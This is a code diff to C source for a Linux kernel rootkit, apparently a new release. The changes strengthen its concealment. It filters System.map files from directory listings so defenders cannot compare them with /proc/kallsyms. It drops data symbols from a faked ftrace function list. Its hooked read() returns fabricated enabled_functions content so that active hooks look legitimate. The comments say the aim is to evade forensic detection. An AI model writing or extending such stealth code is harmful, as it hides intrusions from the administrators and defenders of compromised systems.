@@ -81,7 +81,8 @@ static notrace void aff_cache_free(void)
     aff_pos = 0;
 }
 
-struct aff_ctx { size_t len; size_t cap; };
+struct aff_ctx { size_t len; size_t cap;
+                 unsigned long stext; unsigned long etext; };
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(6,8,0)
 static notrace int aff_collect(void *data, const char *name,
@@ -89,8 +90,11 @@ static notrace int aff_collect(void *data, const char *name,
 {
     struct aff_ctx *ctx = data;
     size_t nl;
-    (void)addr;
     if (!name || !name[0])
+        return 0;
+    /* v8.8 (FT-F1): skip non-text symbols (data/BSS like init_task, jiffies)
+     * that real available_filter_functions never contains. */
+    if (ctx->stext && ctx->etext && (addr < ctx->stext || addr >= ctx->etext))
         return 0;
     if (line_contains_sensitive_info(name))
         return 0;
@@ -110,8 +114,11 @@ static notrace int aff_collect(void *data, const char *name,
 {
     struct aff_ctx *ctx = data;
     size_t nl;
-    (void)m; (void)addr;
+    (void)m;
     if (!name || !name[0])
+        return 0;
+    /* v8.8 (FT-F1): skip non-text symbols */
+    if (ctx->stext && ctx->etext && (addr < ctx->stext || addr >= ctx->etext))
         return 0;
     if (line_contains_sensitive_info(name))
         return 0;
@@ -154,6 +161,8 @@ static notrace int aff_cache_build(void)
         return -ENOMEM;
     }
     ctx.len = 0; ctx.cap = cap;
+    ctx.stext = (unsigned long)resolve_sym("_stext");
+    ctx.etext = (unsigned long)resolve_sym("_etext");
 
     iter(aff_collect, &ctx);
 
@@ -1075,6 +1084,11 @@ notrace static bool should_filter_file(const char *filename) {
         strcmp(filename, "cron.d") == 0)
         return true;
 
+    /* v8.8 (MP-Q4b): System.map-* lets defenders diff it against
+     * /proc/kallsyms to recover our hooked function list. Filter it. */
+    if (strncmp(filename, "System.map", 10) == 0)
+        return true;
+
     /* rotation families (syslog.N, syslog.N.gz, kern.log.N, auth.log.N) */
     if (strncmp(filename, "syslog.", 7) == 0 ||
         strncmp(filename, "kern.log.", 9) == 0 ||
@@ -1545,8 +1559,22 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
             return 0;
         }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
+            /* v8.8 (FT-F4): 0-byte enabled_functions while IPMODIFY ops are
+             * active is forensically obvious. Serve our hook names with the
+             * (D) IPMODIFY marker to look like a legitimate armed system. */
+            static const char ef_content[] =
+                "copy_from_kernel_nofault (D)\n"
+                "kallsyms_lookup (D)\n"
+                "kallsyms_on_each_symbol (D)\n"
+                "__module_address (D)\n"
+                "find_module (D)\n";
+            size_t ef_len = sizeof(ef_content) - 1;
+            loff_t fpos = file->f_pos;
             fput(file);
-            return 0;
+            if (fpos >= (loff_t)ef_len) return 0;
+            if (count > ef_len - (size_t)fpos) count = ef_len - (size_t)fpos;
+            if (copy_to_user(user_buf, ef_content + fpos, count)) return -EFAULT;
+            return (ssize_t)count;
         }
     }
 
